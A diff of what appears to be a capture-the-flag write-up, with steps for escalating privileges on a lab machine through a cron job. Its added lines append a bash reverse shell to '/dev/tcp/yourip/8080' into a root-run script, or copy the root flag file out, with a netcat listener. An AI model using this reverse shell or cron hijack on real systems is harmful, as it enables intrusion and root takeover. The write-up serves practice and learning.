@@ -37,11 +37,20 @@ we got username and a password (encoded with binary)
 
 login message is suspicious look for cronjobs
 
+
 `cat /etc/crontab`
+
+there is a file named mysecretjob.sh
 
 `cd /var/www/`
 
-`echo "bash -i >& /dev/tcp/yourip/8080 0>&1" >> .mysecretcronjob.sh` **Or** `cat /root/.root.txt > /home/boring/root.txt`
+move to directory
+
+`echo "bash -i >& /dev/tcp/yourip/8080 0>&1" >> .mysecretcronjob.sh` 
+
+**Or** 
+
+`cat /root/.root.txt > /home/boring/root.txt`
 
 `nc -lnvp 8080`
 
